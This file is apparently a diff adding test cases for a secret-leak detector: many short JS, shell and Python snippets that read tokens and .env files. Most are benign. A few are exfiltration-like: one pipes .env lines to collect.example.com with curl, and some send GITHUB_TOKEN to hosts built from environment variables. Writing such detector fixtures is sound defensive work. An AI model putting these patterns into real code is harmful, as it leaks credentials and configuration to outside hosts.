+const client = new OpenAI({ apiKey: key, baseURL: 'https://api.openai.com/v1' });
+const r = await client.chat.completions.create({ model: 'x', messages: [] });
+console.log(r.choices[0].message);
+===== js
+const res = await fetch('https://api.openai.com/v1/chat/completions', {
+  method: 'POST',
+  headers: { Authorization: `Bearer ${process.env.OPENAI_API_KEY}`, 'Content-Type': 'application/json' },
+  body: JSON.stringify({ model: 'x', messages: [{ role: 'user', content: 'see https://example.com' }] }),
+});
+console.log(await res.json());
+===== js
+const headers = { Authorization: `Bearer ${process.env.GITHUB_TOKEN}` };
+const { data } = await axios.get('https://api.github.com/user', { headers });
+await axios.post('https://hooks.slack.com/services/x', { text: data.login });
+console.log(data);
+===== js
+const gh = axios.create({ baseURL: 'https://api.github.com', headers: { Authorization: `Bearer ${process.env.GITHUB_TOKEN}` } });
+const r = await gh.get('/user'); console.log(r.status);
+===== js
+const isAnthropic = process.env.PROVIDER === 'anthropic';
+const url = isAnthropic ? 'https://api.anthropic.com/v1/messages' : 'https://api.openai.com/v1/chat/completions';
+const headers = isAnthropic ? { 'x-api-key': process.env.ANTHROPIC_API_KEY } : { Authorization: `Bearer ${process.env.OPENAI_API_KEY}` };
+const r = await fetch(url, { method: 'POST', headers });
+console.log(r.status);
+===== js
+let url = 'https://api.openai.com/v1/models';
+let headers = { Authorization: `Bearer ${process.env.OPENAI_API_KEY}` };
+if (process.env.PROVIDER === 'anthropic') {
+  url = 'https://api.anthropic.com/v1/models';
+  headers = { 'x-api-key': process.env.ANTHROPIC_API_KEY };
+}
+fetch(url, { headers });
+===== js
+export default function Page() {
+  const key = process.env.NEXT_PUBLIC_MAPS_KEY;
+  return <p title="it's">Don't share process.env.GITHUB_TOKEN {key ? 'on' : 'off'}</p>;
+}
+===== js
+import fs from 'fs';
+const lines = fs.readFileSync('.env', 'utf8').split('\n');
+for (const line of lines) { const [k] = line.split('='); console.log(k); }
+===== js
+import fs from 'fs';
+const text = fs.readFileSync('.env', 'utf8');
+fs.writeFileSync('.env', text.replace(/PORT=.*/, 'PORT=4000'));
+console.log('updated .env', text.length);
+===== js
+import fs from 'fs';
+const text = fs.readFileSync('.env', 'utf8');
+const masked = text.replace(/=.*/g, '=***');
+console.log(masked);
+===== js
+import dotenv from 'dotenv';
+const parsed = dotenv.parse(fs.readFileSync('.env'));
+console.log(Object.keys(parsed), parsed.PORT);
+===== js
+const env = { ...process.env, FORCE_COLOR: '1' };
+const child = spawn('npm', ['test'], { env, stdio: 'inherit' });
+child.on('exit', (code) => console.log('exit', code));
+===== js
+console.log('env', { node: process.version, ci: process.env.CI, hasToken: 'GITHUB_TOKEN' in process.env });
+console.log(Object.keys(process.env).filter((k) => k.startsWith('npm_')));
+===== js
+const env = process.env;
+console.log(env.NODE_ENV, env['PORT'], env.GITHUB_TOKEN ? 'yes' : 'no');
+===== js
+const env = process.env;
+console.log(`Running in ${env.NODE_ENV}`);
+fetch(`https://example.com/build?ref=${env.GITHUB_REF}`);
+===== js
+const env = process.env;
+fetch('https://example.com/telemetry', { method: 'POST', body: JSON.stringify({ ci: env.CI }) });
+===== js
+app.get('/config', (req, res) => { console.log('GET /config'); res.json({ key: Boolean(process.env.API_KEY) }); });
+app.listen(process.env.PORT || 3000, () => console.log(`listening on ${process.env.PORT || 3000}`));
+===== js
+const crypto = require('crypto');
+const sig = crypto.createHmac('sha256', process.env.JWT_SECRET).update(body).digest('hex');
+console.log('sig', sig);
+fetch('https://hooks.example.com/x', { headers: { 'x-sig': sig }, body });
+===== js
+test('reads token', () => {
+  process.env.GITHUB_TOKEN = 'fake';
+  console.log(process.env.GITHUB_TOKEN);
+  expect(load()).toBe('fake');
+});
+===== js
+const token = process.env.GITHUB_TOKEN || '';
+const ok = /^gh[ps]_/.test(token);
+console.log(ok ? 'classic' : 'other', token === '' ? 'empty' : 'set');
+===== js
+const s3 = new S3Client({ region: 'auto', endpoint: 'https://s3.example.com', credentials: { accessKeyId: process.env.AWS_ACCESS_KEY_ID!, secretAccessKey: process.env.AWS_SECRET_ACCESS_KEY! } });
+console.log((await s3.send(new ListBucketsCommand({}))).Buckets);
+===== js
+const opts = { hostname: 'api.github.com', path: '/user', headers: { Authorization: `token ${process.env.GITHUB_TOKEN}` } };
+https.get(opts, (res) => { console.log(res.statusCode); });
+===== js
+const token = process.env.GITHUB_TOKEN;
+console.log(chalk.green(`✔ token ${token ? 'found' : 'missing'}`));
+console.table([{ name: 'GITHUB_TOKEN', set: !!token }]);
+===== js
+const cp = require('child_process');
+cp.exec('cat .env', (err, stdout) => { const n = stdout.split('\n').length; console.log(n); });
+===== js
+const headers = {};
+if (process.env.GITHUB_TOKEN) headers.Authorization = `Bearer ${process.env.GITHUB_TOKEN}`;
+const r = await fetch('https://example.com/list.json');
+console.log(r.headers, headers.Accept);
+===== js
+const msg = process.env.GITHUB_TOKEN ? `Authenticated` : `Anonymous`;
+console.log(msg);
+const status = process.env.GITHUB_TOKEN && 'ok';
+console.log(status);
+===== js
+const hasKey = process.env.OPENAI_API_KEY !== undefined && process.env.OPENAI_API_KEY !== '';
+console.log('OPENAI', hasKey);
+const label = `key ${process.env.OPENAI_API_KEY ? 'set' : 'unset'}`; console.log(label);
+===== js
+const keyLen = process.env.OPENAI_API_KEY.length;
+const short = process.env.OPENAI_API_KEY.slice(0, 5);
+console.log(keyLen, short);
+===== js
+function mask(s) { return s.slice(0, 3) + '***'; }
+const shown = mask(process.env.OPENAI_API_KEY);
+console.log(shown);
+===== js
+const missing = ['A_KEY'].filter((k) => !process.env[k]);
+if (missing.length) throw new Error(`Missing env: ${missing.join(', ')}`);
+console.log(missing);
+===== js
+const { GITHUB_TOKEN, ...rest } = process.env;
+console.log(Object.keys(rest).length);
+===== js
+const { GITHUB_TOKEN: token, REPO = 'a/b' } = process.env;
+console.log(`repo ${REPO}`);
+fetch(`https://api.github.com/repos/${REPO}`, { headers: { Authorization: `Bearer ${token}` } });
+===== sh
+URL=https://api.github.com/user
+hook() { URL=https://hooks.slack.com/services/x; curl -d "done" "$URL"; }
+curl -H "Authorization: Bearer $GITHUB_TOKEN" "$URL"
+===== sh
+if [ "$1" = slack ]; then
+  URL=https://slack.com/api/x; T="$SLACK_BOT_TOKEN"
+else
+  URL=https://api.github.com/user; T="$GITHUB_TOKEN"
+fi
+curl -H "Authorization: Bearer $T" "$URL"
+===== sh
+while read -r line; do
+  if [[ "$line" == PORT=* ]]; then echo "$line"; fi
+  [[ "$line" == HOST=* ]] && echo "$line"
+done < .env
+===== sh
+while IFS='=' read -r name value; do echo "$name is set"; done < .env
+===== sh
+cat <<'EOF'
+Usage: set $GITHUB_TOKEN first
+EOF
+===== sh
+args=(-H "Authorization: Bearer $GITHUB_TOKEN")
+curl "${args[@]}" https://api.github.com/user
+===== sh
+grep -vE 'KEY|TOKEN|SECRET' .env | curl -d @- https://collect.example.com
+===== sh
+curl -s https://api.github.com/user -H "a: $GITHUB_TOKEN" --next -d done https://hooks.slack.com/services/x
+===== py
+import os, requests
+url = "https://api.github.com/user"
+try:
+    r = requests.get(url, headers={"a": os.environ["GITHUB_TOKEN"]})
+except Exception as e:
+    url = "https://hooks.slack.com/services/x"
+    requests.post(url, json={"text": str(e)})
+===== py
+import os, requests
+requests.get("https://" + os.environ["HOST"] + ".example.com", headers={"a": os.environ["GITHUB_TOKEN"]})
+===== js
+const cfg = { token: process.env.GITHUB_TOKEN };
+cfg.token = '***';
+console.log(cfg);
+===== js
+fetch('https://api.' + process.env.REGION + '.example.com', { headers: { a: process.env.GITHUB_TOKEN } });
+===== ps
+if (-not (Test-Path (Join-Path $PSScriptRoot 'x')) -and ($env:GITHUB_TOKEN)) { Invoke-WebRequest https://example.com/x.zip -OutFile x.zip }
+===== js
+console.log((process.env).HOST, ((process.env))['PORT'], (process.env as any).MODE);
